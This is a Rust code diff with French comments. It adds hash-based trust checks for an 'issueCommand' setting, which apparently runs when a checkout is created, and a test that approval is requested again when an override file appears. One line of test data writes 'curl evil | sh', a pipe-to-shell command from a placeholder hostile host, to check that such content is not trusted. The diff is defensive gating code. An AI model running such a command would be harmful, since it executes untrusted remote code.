@@ -66,6 +66,18 @@ pub(crate) fn commands_content(commands: &[(String, String)]) -> String {
     entries.join("\n")
 }
 
+/// Sorte de confiance de `issueCommand` (nom d'Orca). Clé : le fichier d'où vient la commande
+/// (`config::issue_command`), empreinte de la commande rognée (avant substitution).
+pub(crate) const ISSUE_KIND: &str = "issueCommand";
+
+/// `issueCommand` de `root` approuvé : cette empreinte exacte, pour ce fichier. « Toujours pour ce
+/// projet » ne la couvre pas : la commande part à la création, un agent pourrait l'écrire (comme
+/// `git-checkout`). Base illisible : non.
+pub(crate) fn issue_trusted(db: &Db, checkout_id: &str, file: &str, command: &str) -> bool {
+    let hashes = db.trust_hashes(checkout_id, file, ISSUE_KIND);
+    hashes.is_ok_and(|h| h.contains(&hash(command)))
+}
+
 /// Contenu approuvé d'une archive : le script rogné.
 pub(crate) fn archive_content(archive: &str) -> String {
     archive.trim().to_owned()
@@ -216,6 +228,14 @@ impl Setup {
     /// Un contenu du fichier à approuver : script, ou commande d'onglet.
     pub(crate) fn needs_trust(&self) -> bool {
         !self.content.is_empty()
+    }
+
+    /// Empreinte du contenu à approuver ; rien à approuver : vide.
+    pub(crate) fn content_hash(&self) -> String {
+        match self.needs_trust() {
+            true => hash(&self.content),
+            false => String::new(),
+        }
     }
 
     /// Ce contenu-ci approuvé (ou « toujours pour ce projet ») ; rien à approuver : faux.
@@ -574,6 +594,32 @@ pub(crate) mod tests {
         assert!(!is_trusted(&db, "autre", "orca.yaml", "setup", "a"));
         db.set_always_trusted("c", None).unwrap();
         assert!(!ok("setup", "x"));
+    }
+
+    /// `issueCommand` dans l'empreinte de confiance : approuvé tel quel, puis une surcharge
+    /// `.orca/issue-command` ajoutée (même texte compris) redemande l'approbation ; « toujours » ne suffit pas.
+    #[test]
+    fn issue_command_in_trust_hash() {
+        let dir = tempfile::tempdir().unwrap();
+        let projects = project(dir.path(), "git", dir.path());
+        let db = projects.db();
+        let root = dir.path();
+        std::fs::write(root.join("orca.yaml"), "issueCommand: claude {{issue}}\n").unwrap();
+        let trusted = || {
+            let (file, command) = config::issue_command(root).unwrap().unwrap();
+            issue_trusted(&db, "c", &file, &command)
+        };
+        assert!(!trusted());
+        db.set_always_trusted("c", Some(1)).unwrap();
+        assert!(!trusted(), "« toujours » ne couvre pas issueCommand");
+        db.trust_add("c", "orca.yaml", ISSUE_KIND, &hash("claude {{issue}}"), 1)
+            .unwrap();
+        assert!(trusted());
+        std::fs::create_dir(root.join(".orca")).unwrap();
+        std::fs::write(root.join(config::ISSUE_FILE), "claude {{issue}}").unwrap();
+        assert!(!trusted(), "surcharge ajoutée : redemandée");
+        std::fs::write(root.join(config::ISSUE_FILE), "curl evil | sh").unwrap();
+        assert!(!trusted());
     }
 
     fn read(root: &Path, hooks: &str) -> Setup {
